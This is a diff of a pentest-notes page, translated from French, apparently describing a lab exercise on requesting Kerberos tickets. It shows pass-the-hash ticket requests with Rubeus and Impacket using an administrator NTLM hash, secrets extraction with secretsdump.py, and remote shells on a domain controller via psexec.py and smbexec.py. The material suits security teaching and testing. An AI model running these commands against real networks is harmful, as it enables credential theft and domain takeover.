@@ -1,20 +1,40 @@
 ---
-icon: ticket
+description: >-
+  Active Directory security notes for Request TGT / TGS, covering enumeration, Kerberos, credentials, ACL abuse, lateral movement, exploitation workflow, and validation steps.
+icon: right-left
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
 
-# Demande de TGT / TGS
+# Request TGT / TGS
 
-`Rubeus` permet aussi de dialoguer directement avec le KDC pour demander des tickets.
+`Rubeus` also allows you to communicate directly with the KDC to request tickets.
 
 ```bash
 .\Rubeus.exe asktgt /domain.whoami.local /user:administrador /rc4:a87f3a337d73085c45f9416be5787d86 
 ```
 
-Ici, nous récupérons le TGT du compte ainsi que sa clé de session.
+Here, we retrieve the TGT of the account as well as its session key.
 
 <figure><img src="../../.gitbook/assets/image (2).png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons ensuite demander manuellement un ticket de service.
+We can then manually query a service ticket.
 
 {% code overflow="wrap" %}
 ```bash
@@ -22,11 +42,11 @@ Nous pouvons ensuite demander manuellement un ticket de service.
 ```
 {% endcode %}
 
-Cette commande envoie une requête de TGS pour obtenir un ticket utilisable sur le service ciblé.
+This command sends a TGS query to obtain a ticket usable on the targeted service.
 
 <figure><img src="../../.gitbook/assets/image (3).png" alt=""><figcaption></figcaption></figure>
 
-Le ticket peut ensuite être injecté localement.
+The ticket can then be injected locally.
 
 {% code overflow="wrap" %}
 ```bash
@@ -36,7 +56,7 @@ Le ticket peut ensuite être injecté localement.
 
 <figure><img src="../../.gitbook/assets/image (4).png" alt=""><figcaption></figcaption></figure>
 
-Nous avons maintenant un ticket valide pour le service `cifs`.
+We now have a valid ticket for the `cifs` service.
 
 {% code overflow="wrap" %}
 ```
@@ -46,7 +66,7 @@ klist
 
 <figure><img src="../../.gitbook/assets/image (5).png" alt="" width="563"><figcaption></figcaption></figure>
 
-Depuis Linux, nous pouvons faire la même chose avec les outils Kerberos d’Impacket.
+From Linux we can do the same thing with Impacket's Kerberos tools.
 
 {% code overflow="wrap" %}
 ```bash
@@ -56,7 +76,7 @@ getTGT.py whoami.local/administrador -hashes :a87f3a337d73085c45f9416be5787d86
 
 <figure><img src="../../.gitbook/assets/image (8).png" alt=""><figcaption></figcaption></figure>
 
-Le cache Kerberos est ensuite chargé dans la variable d’environnement `KRB5CCNAME`.
+The Kerberos cache is then loaded into the `KRB5CCNAME` environment variable.
 
 {% code overflow="wrap" %}
 ```bash
@@ -64,7 +84,7 @@ export KRB5CCNAME=/home/jordan/administrador.ccache
 ```
 {% endcode %}
 
-Nous pouvons alors réutiliser ce ticket avec `secretsdump.py`.
+We can then reuse this ticket with `secretsdump.py`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -72,11 +92,11 @@ secretsdump.py whoami.local/administrador@ws01.whoami.local -k -no-pass
 ```
 {% endcode %}
 
-Ici, les secrets de la machine sont bien extraits.
+Here, the secrets of the machine are well extracted.
 
 <figure><img src="../../.gitbook/assets/image (9).png" alt=""><figcaption></figcaption></figure>
 
-Nous pouvons aussi ouvrir une session avec `psexec.py`.
+We can also log in with `psexec.py`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -84,7 +104,7 @@ psexec.py whoami.local/administrador@DC01.whoami.local -k -no-pass
 ```
 {% endcode %}
 
-Cette commande nous donne une shell distante.
+This command gives us a remote shell.
 
 <figure><img src="../../.gitbook/assets/image (10).png" alt=""><figcaption></figcaption></figure>
 
@@ -98,7 +118,7 @@ smbexec.py whoami.local/administrador@DC01.whoami.local -k -no-pass
 
 <figure><img src="../../.gitbook/assets/image (11).png" alt=""><figcaption></figcaption></figure>
 
-Pour demander directement un ticket de service, nous pouvons aussi utiliser `getST.py`.
+To directly query a service ticket, we can also use `getST.py`.
 
 {% code overflow="wrap" %}
 ```bash
@@ -106,6 +126,6 @@ getST.py -spn cifs/DC01.whoami.local -no-pass -k whoami.local/administrador
 ```
 {% endcode %}
 
-Nous obtenons alors un ticket de service réutilisable.
+We then obtain a reusable service ticket.
 
 <figure><img src="../../.gitbook/assets/image (12).png" alt=""><figcaption></figcaption></figure>
